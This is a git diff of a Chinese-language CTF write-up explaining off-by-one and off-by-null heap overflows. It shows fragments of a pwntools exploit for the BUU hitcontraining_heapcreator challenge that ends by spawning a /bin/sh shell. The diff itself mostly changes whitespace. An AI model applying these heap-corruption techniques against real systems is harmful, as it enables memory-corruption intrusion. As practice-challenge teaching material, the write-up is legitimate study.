@@ -6,17 +6,11 @@ tags: ["ctfwp", "heap"]
 category: ctf
 draft: false
 ---
-
-aaaaaaaaaaa
-
-
 **Off by one 和 Off by null** 都是一种发生在程序中的非预期函数功能，指非预期的溢出一个字节,或者非预期溢出 `\x00` 这个字节。利用其手法，涉及 libc malloc这个手法的前向合并和后向合并
 
-
-本质上都是通过多溢出的字节修改 chunk 块的`size`或`prev_inuse`位，来使得chunk在被释放时候发生重叠覆盖，从而获取可控制的非法内存 
+本质上都是通过多溢出的字节修改 chunk 块的`size`或`prev_inuse`位，来使得chunk在被释放时候发生重叠覆盖，从而获取可控制的非法内存
 
 ## 例题 BUU-hitcontraining_heapcreator
-
 
 ```python
 from pwn import *
@@ -41,7 +35,7 @@ libc = ELF("./libc-2.23.so")
 
 def menu(index: int):
     global p
-    
+  
     p.recvuntil(b"Your choice :")
     p.sendline(str(index).encode())
 
@@ -52,7 +46,7 @@ def create(size: int, content: bytes):
 
     p.recvuntil(b"Size of Heap : ")
     p.sendline(str(size).encode())
-    
+  
     p.recvuntil(b"Content of heap:")
     p.send(content)
 
@@ -71,7 +65,7 @@ def delete(index: int):
     global p
 
     menu(4)
-    
+  
     p.recvuntil(b"Index :")
     p.sendline(str(index).encode())
 
@@ -137,8 +131,3 @@ edit(0,b'/bin/sh\x00')
 delete(0) 
 p.interactive()
 ```
-
-
-
-
-
